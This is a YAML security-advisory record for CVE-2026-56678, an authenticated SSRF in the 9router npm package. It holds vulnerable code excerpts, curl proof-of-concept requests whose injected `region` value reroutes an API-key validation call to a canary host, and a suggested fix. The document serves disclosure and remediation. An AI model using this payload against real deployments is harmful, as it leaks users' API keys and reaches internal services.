@@ -1,0 +1,420 @@
+advisory_id: GHSA-6mwv-4mrm-5p3m
+datasource_id: github_osv/GHSA-6mwv-4mrm-5p3m
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-6mwv-4mrm-5p3m/GHSA-6mwv-4mrm-5p3m.json
+aliases:
+  - CVE-2026-56678
+summary: |
+  9router: Kiro region injection allows authenticated SSRF with Authorization header forwarding
+  ### Summary
+
+  The Kiro API-key validation endpoint builds an upstream URL using a user-controlled
+  `region` value. By supplying a crafted region such as `kiro-canary.local:8443#`, an
+  authenticated attacker can cause 9router to send the Kiro validation request to an
+  attacker-controlled host under the constructed `codewhisperer.<region>` hostname. The
+  request forwards the submitted Kiro API key as an `Authorization: Bearer` header.
+
+  ### Details
+
+  - **Affected version / commit:** 9router v0.5.2 @ `5da508a`.
+  - **Endpoint:** `POST /api/oauth/kiro/api-key`.
+  - **Correct runtime payload:** `region: "kiro-canary.local:8443#"`.
+  - Do **not** use the old `@host#` payload (`region: "@kiro-canary.local:8443#"`); it is
+    blocked by Node/undici `fetch()` because it creates URL credentials
+    (`"Request cannot be constructed from a URL that includes credentials"`).
+  - **Constructed upstream host becomes:** `codewhisperer.kiro-canary.local:8443`
+    (the `#` turns the trailing `.amazonaws.com` into a URL fragment).
+  - HTTPS canary captured: `Authorization: Bearer DUMMY_KIRO_API_KEY_FOR_LOCAL_REPRO`.
+  - TLS verification was **not** globally disabled; the reproduction uses a local CA via
+    `NODE_EXTRA_CA_CERTS`.
+  - The no-auth control returns 401, so this standalone issue is **authenticated**.
+  - `SameSite=Lax` on the session cookie prevents cross-site POST cookie delivery, so do
+    **not** claim drive-by CSRF unless another same-site / auth-bypass primitive is
+    chained.
+
+  **Root cause.** The route reads `region` straight from the request body and passes it,
+  unvalidated, into the upstream URL template; the bearer credential is forwarded to that
+  host, and the upstream response body is reflected back to the client on error:
+
+  ```js
+  // src/app/api/oauth/kiro/api-key/route.js
+  const { apiKey, region } = await request.json();
+  ...
+  const credential = await kiroService.validateApiKey(apiKey, region || "us-east-1");
+  ...
+  } catch (error) {
+    return NextResponse.json({ error: error.message }, { status: 500 });   // reflects upstream body
+  }
+  ```
+
+  ```js
+  // src/lib/oauth/services/kiro.js — listAvailableProfiles()
+  const endpoint = `https://codewhisperer.${region}.amazonaws.com`;        // region interpolated
+  const response = await fetch(endpoint, {
+    method: "POST",
+    headers: {
+      "x-amz-target": "AmazonCodeWhispererService.ListAvailableProfiles",
+      "Authorization": `Bearer ${accessToken}`,                            // credential forwarded
+      ...
+    },
+    body: JSON.stringify({ maxResults: 10 }),
+  });
+  if (!response.ok) {
+    const error = await response.text();
+    throw new Error(`Failed to list profiles: ${error}`);                  // upstream body -> error.message
+  }
+  ```
+
+  There is no allowlist on `region`, and the call uses the default fetch dispatcher (no
+  internal-IP denylist / DNS pinning), so a `codewhisperer.<attacker-domain>` that resolves
+  to an internal address (e.g. `169.254.169.254` or RFC1918) would be reached.
+
+  ### PoC
+
+  Start the package:
+
+  ```bash
+  docker compose up --build
+  ```
+
+  The endpoint is authenticated, so first obtain a dashboard session using the password
+  configured in `docker-compose.yml` (`INITIAL_PASSWORD`), saving the cookie:
+
+  ```bash
+  curl -i -c session.txt -X POST http://127.0.0.1:18184/api/auth/login \
+    -H "Content-Type: application/json" \
+    -d '{"password":"repro-dashboard-pass"}'
+  ```
+
+  Then send the region-injection request with that session cookie:
+
+  ```bash
+  curl -i -b session.txt -X POST http://127.0.0.1:18184/api/oauth/kiro/api-key \
+    -H "Content-Type: application/json" \
+    -d '{"apiKey":"DUMMY_KIRO_API_KEY_FOR_LOCAL_REPRO","region":"kiro-canary.local:8443#"}'
+  ```
+
+  Expected:
+
+  - 9router returns a 500 whose body contains a controlled canary marker, indicating the
+    validation request reached the canary and its response was reflected.
+  - `docker compose logs kiro-canary` shows a request with:
+    - `Host: codewhisperer.kiro-canary.local:8443`
+    - `Authorization: Bearer DUMMY_KIRO_API_KEY_FOR_LOCAL_REPRO`
+
+  No-auth control (no session cookie):
+
+  ```bash
+  curl -i -X POST http://127.0.0.1:18184/api/oauth/kiro/api-key \
+    -H "Content-Type: application/json" \
+    -d '{"apiKey":"DUMMY_KIRO_API_KEY_FOR_LOCAL_REPRO","region":"kiro-canary.local:8443#"}'
+  ```
+
+  Expected: 401 Unauthorized.
+
+  Safe-region control (`region: "us-east-1"`): no canary hit; the blackholed AWS host is
+  never contacted.
+
+  ### Impact
+
+  An authenticated attacker can make the server send a Kiro validation request to an
+  attacker-controlled host and forward the submitted Kiro API key in the Authorization
+  header. This can be used for SSRF and credential forwarding during Kiro API-key
+  validation. The issue is authenticated as a standalone bug.
+
+  ### Screenshots
+
+  The following screenshots show the safe-region control, the region-injection SSRF trigger, the HTTPS canary evidence, and the no-auth control.
+
+  #### 1. Safe-region control — normal Kiro validation path
+
+  <img width="1548" height="831" alt="01-kiro-safe-region-control" src="https://github.com/user-attachments/assets/0a07d82c-16f0-4af3-97f2-145578c9e47b" />
+
+  >**An authenticated request to `/api/oauth/kiro/api-key` using the valid region `us-east-1` and a dummy API key completes normally with `200 OK`. This establishes the expected non-malicious validation path.**
+
+  #### 2. Region-injection SSRF trigger — canary marker reflected
+
+  <img width="1547" height="840" alt="02-kiro-region-injection-ssrf-500-reflection" src="https://github.com/user-attachments/assets/f31a1471-ce8b-490c-a439-58089b3ac780" />
+
+  >**An authenticated request supplies the crafted region value `kiro-canary.local:8443#`. Because the upstream URL is built from the raw `region` value, the request is routed to the attacker-controlled canary host under the constructed `codewhisperer.<attacker-domain>` hostname. The response contains a canary marker, confirming the server-side request reached the controlled endpoint.**
+
+  #### 3. HTTPS canary evidence — Authorization header forwarded
+
+  <img width="1476" height="960" alt="03-kiro-canary-authorization-captured" src="https://github.com/user-attachments/assets/2f445daa-307b-4223-92e8-7482d745d2b1" />
+
+  >**The HTTPS canary logs show a server-side request from the 9router container with `Host: codewhisperer.kiro-canary.local:8443` and `Authorization: Bearer DUMMY_KIRO_API_KEY_FOR_LOCAL_REPRO`. This confirms that the injected region controls the constructed upstream host and that 9router forwards the submitted Kiro API key to that host.**
+
+  #### 4. No-auth control — endpoint requires authentication
+
+  <img width="1544" height="839" alt="04-kiro-no-auth-control-401" src="https://github.com/user-attachments/assets/664955ab-35a3-4c5f-bd5e-bd049f17b0c9" />
+
+  >**The same region-injection payload is sent without an authenticated session cookie, and the server returns `401 Unauthorized`. This confirms the issue is authenticated as a standalone vulnerability and should not be described as unauthenticated unless it is chained with a separate authentication bypass.**
+
+  ### Suggested Fix
+
+  - Validate `region` against a strict allowlist of known Kiro/AWS regions
+    (e.g. `^[a-z]{2}-[a-z]+-\d$`).
+  - Construct upstream endpoints only from fixed enum values.
+  - Reject region values containing colon, slash, hash, at-sign, userinfo, whitespace, or
+    hostname separators.
+  - After URL construction, validate that the final hostname exactly matches the expected
+    AWS/Kiro hostname pattern.
+  - Do not forward Authorization headers to hosts derived from untrusted input, and stop
+    reflecting upstream response bodies in `error.message`.
+impacted_packages:
+  - purl: pkg:npm/9router
+    affected_versions: vers:npm/<=0.5.2
+    fixed_versions: vers:npm/0.5.6
+    affected_packages:
+      - pkg:npm/9router@0.2.13
+      - pkg:npm/9router@0.2.14
+      - pkg:npm/9router@0.2.15
+      - pkg:npm/9router@0.2.16
+      - pkg:npm/9router@0.2.17
+      - pkg:npm/9router@0.2.18
+      - pkg:npm/9router@0.2.19
+      - pkg:npm/9router@0.2.20
+      - pkg:npm/9router@0.2.21
+      - pkg:npm/9router@0.2.22
+      - pkg:npm/9router@0.2.23
+      - pkg:npm/9router@0.2.24
+      - pkg:npm/9router@0.2.25
+      - pkg:npm/9router@0.2.26
+      - pkg:npm/9router@0.2.27
+      - pkg:npm/9router@0.2.29
+      - pkg:npm/9router@0.2.30
+      - pkg:npm/9router@0.2.31
+      - pkg:npm/9router@0.2.32
+      - pkg:npm/9router@0.2.33
+      - pkg:npm/9router@0.2.34
+      - pkg:npm/9router@0.2.36
+      - pkg:npm/9router@0.2.37
+      - pkg:npm/9router@0.2.38
+      - pkg:npm/9router@0.2.39
+      - pkg:npm/9router@0.2.40
+      - pkg:npm/9router@0.2.41
+      - pkg:npm/9router@0.2.42
+      - pkg:npm/9router@0.2.43
+      - pkg:npm/9router@0.2.44
+      - pkg:npm/9router@0.2.45
+      - pkg:npm/9router@0.2.46
+      - pkg:npm/9router@0.2.47
+      - pkg:npm/9router@0.2.48
+      - pkg:npm/9router@0.2.49
+      - pkg:npm/9router@0.2.50
+      - pkg:npm/9router@0.2.51
+      - pkg:npm/9router@0.2.52
+      - pkg:npm/9router@0.2.53
+      - pkg:npm/9router@0.2.54
+      - pkg:npm/9router@0.2.56
+      - pkg:npm/9router@0.2.57
+      - pkg:npm/9router@0.2.58
+      - pkg:npm/9router@0.2.59
+      - pkg:npm/9router@0.2.60
+      - pkg:npm/9router@0.2.61
+      - pkg:npm/9router@0.2.62
+      - pkg:npm/9router@0.2.63
+      - pkg:npm/9router@0.2.64
+      - pkg:npm/9router@0.2.65
+      - pkg:npm/9router@0.2.66
+      - pkg:npm/9router@0.2.67
+      - pkg:npm/9router@0.2.68
+      - pkg:npm/9router@0.2.70
+      - pkg:npm/9router@0.2.71
+      - pkg:npm/9router@0.2.72
+      - pkg:npm/9router@0.2.73
+      - pkg:npm/9router@0.2.74
+      - pkg:npm/9router@0.2.75
+      - pkg:npm/9router@0.2.76
+      - pkg:npm/9router@0.2.77
+      - pkg:npm/9router@0.2.78
+      - pkg:npm/9router@0.2.79
+      - pkg:npm/9router@0.2.80
+      - pkg:npm/9router@0.2.81
+      - pkg:npm/9router@0.2.83
+      - pkg:npm/9router@0.2.84
+      - pkg:npm/9router@0.2.87
+      - pkg:npm/9router@0.2.88
+      - pkg:npm/9router@0.2.89
+      - pkg:npm/9router@0.2.90
+      - pkg:npm/9router@0.2.91
+      - pkg:npm/9router@0.2.92
+      - pkg:npm/9router@0.2.93
+      - pkg:npm/9router@0.2.94
+      - pkg:npm/9router@0.2.95
+      - pkg:npm/9router@0.2.96
+      - pkg:npm/9router@0.2.97
+      - pkg:npm/9router@0.2.98
+      - pkg:npm/9router@0.3.3
+      - pkg:npm/9router@0.3.5
+      - pkg:npm/9router@0.3.6
+      - pkg:npm/9router@0.3.7
+      - pkg:npm/9router@0.3.8
+      - pkg:npm/9router@0.3.9
+      - pkg:npm/9router@0.3.10
+      - pkg:npm/9router@0.3.11
+      - pkg:npm/9router@0.3.12
+      - pkg:npm/9router@0.3.13
+      - pkg:npm/9router@0.3.14
+      - pkg:npm/9router@0.3.15
+      - pkg:npm/9router@0.3.16
+      - pkg:npm/9router@0.3.17
+      - pkg:npm/9router@0.3.19
+      - pkg:npm/9router@0.3.20
+      - pkg:npm/9router@0.3.21
+      - pkg:npm/9router@0.3.22
+      - pkg:npm/9router@0.3.23
+      - pkg:npm/9router@0.3.24
+      - pkg:npm/9router@0.3.27
+      - pkg:npm/9router@0.3.28
+      - pkg:npm/9router@0.3.29
+      - pkg:npm/9router@0.3.30
+      - pkg:npm/9router@0.3.31
+      - pkg:npm/9router@0.3.32
+      - pkg:npm/9router@0.3.33
+      - pkg:npm/9router@0.3.34
+      - pkg:npm/9router@0.3.35
+      - pkg:npm/9router@0.3.36
+      - pkg:npm/9router@0.3.40
+      - pkg:npm/9router@0.3.41
+      - pkg:npm/9router@0.3.42
+      - pkg:npm/9router@0.3.44
+      - pkg:npm/9router@0.3.46
+      - pkg:npm/9router@0.3.47
+      - pkg:npm/9router@0.3.48
+      - pkg:npm/9router@0.3.49
+      - pkg:npm/9router@0.3.50
+      - pkg:npm/9router@0.3.51
+      - pkg:npm/9router@0.3.52
+      - pkg:npm/9router@0.3.53
+      - pkg:npm/9router@0.3.54
+      - pkg:npm/9router@0.3.55
+      - pkg:npm/9router@0.3.56
+      - pkg:npm/9router@0.3.57
+      - pkg:npm/9router@0.3.58
+      - pkg:npm/9router@0.3.60
+      - pkg:npm/9router@0.3.61
+      - pkg:npm/9router@0.3.62
+      - pkg:npm/9router@0.3.63
+      - pkg:npm/9router@0.3.64
+      - pkg:npm/9router@0.3.65
+      - pkg:npm/9router@0.3.66
+      - pkg:npm/9router@0.3.68
+      - pkg:npm/9router@0.3.69
+      - pkg:npm/9router@0.3.70
+      - pkg:npm/9router@0.3.71
+      - pkg:npm/9router@0.3.72
+      - pkg:npm/9router@0.3.74
+      - pkg:npm/9router@0.3.75
+      - pkg:npm/9router@0.3.76
+      - pkg:npm/9router@0.3.78
+      - pkg:npm/9router@0.3.79
+      - pkg:npm/9router@0.3.80
+      - pkg:npm/9router@0.3.81
+      - pkg:npm/9router@0.3.82
+      - pkg:npm/9router@0.3.83
+      - pkg:npm/9router@0.3.84
+      - pkg:npm/9router@0.3.85
+      - pkg:npm/9router@0.3.87
+      - pkg:npm/9router@0.3.89
+      - pkg:npm/9router@0.3.90
+      - pkg:npm/9router@0.3.91
+      - pkg:npm/9router@0.3.96
+      - pkg:npm/9router@0.3.97
+      - pkg:npm/9router@0.3.98
+      - pkg:npm/9router@0.3.99
+      - pkg:npm/9router@0.4.1
+      - pkg:npm/9router@0.4.2
+      - pkg:npm/9router@0.4.3
+      - pkg:npm/9router@0.4.5
+      - pkg:npm/9router@0.4.6
+      - pkg:npm/9router@0.4.8
+      - pkg:npm/9router@0.4.9
+      - pkg:npm/9router@0.4.10
+      - pkg:npm/9router@0.4.11
+      - pkg:npm/9router@0.4.12
+      - pkg:npm/9router@0.4.13
+      - pkg:npm/9router@0.4.14
+      - pkg:npm/9router@0.4.15
+      - pkg:npm/9router@0.4.16
+      - pkg:npm/9router@0.4.17
+      - pkg:npm/9router@0.4.18
+      - pkg:npm/9router@0.4.19
+      - pkg:npm/9router@0.4.20
+      - pkg:npm/9router@0.4.25
+      - pkg:npm/9router@0.4.26
+      - pkg:npm/9router@0.4.27
+      - pkg:npm/9router@0.4.28
+      - pkg:npm/9router@0.4.29
+      - pkg:npm/9router@0.4.31
+      - pkg:npm/9router@0.4.33
+      - pkg:npm/9router@0.4.36
+      - pkg:npm/9router@0.4.37
+      - pkg:npm/9router@0.4.39
+      - pkg:npm/9router@0.4.41
+      - pkg:npm/9router@0.4.45
+      - pkg:npm/9router@0.4.46
+      - pkg:npm/9router@0.4.49
+      - pkg:npm/9router@0.4.50
+      - pkg:npm/9router@0.4.52
+      - pkg:npm/9router@0.4.55
+      - pkg:npm/9router@0.4.58
+      - pkg:npm/9router@0.4.59
+      - pkg:npm/9router@0.4.62
+      - pkg:npm/9router@0.4.63
+      - pkg:npm/9router@0.4.66
+      - pkg:npm/9router@0.4.71
+      - pkg:npm/9router@0.4.80
+      - pkg:npm/9router@0.5.2
+    fixed_packages:
+      - pkg:npm/9router@0.5.6
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/decolua/9router
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/decolua/9router
+        commit: 126aa244c5b51b74ab8c7594e3418fcf4437bf6f
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '6.4'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:L/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-6mwv-4mrm-5p3m/GHSA-6mwv-4mrm-5p3m.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-20
+  - CWE-918
+references:
+  - url: https://github.com/decolua/9router
+    reference_type:
+    reference_id:
+  - url: https://github.com/decolua/9router/commit/126aa244c5b51b74ab8c7594e3418fcf4437bf6f
+    reference_type: other
+    reference_id: 126aa244c5b51b74ab8c7594e3418fcf4437bf6f
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-56678
+    reference_type:
+    reference_id: CVE-2026-56678
+  - url: https://github.com/decolua/9router/security/advisories/GHSA-6mwv-4mrm-5p3m
+    reference_type: other
+    reference_id: GHSA-6mwv-4mrm-5p3m
+  - url: https://github.com/decolua/9router/releases/tag/v0.5.6
+    reference_type: other
+    reference_id: v0.5.6
+exploits: []
+status: Published
+date_published: '2026-09-23 18:12:30+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '5.8'
+  risk_score: '2.9'
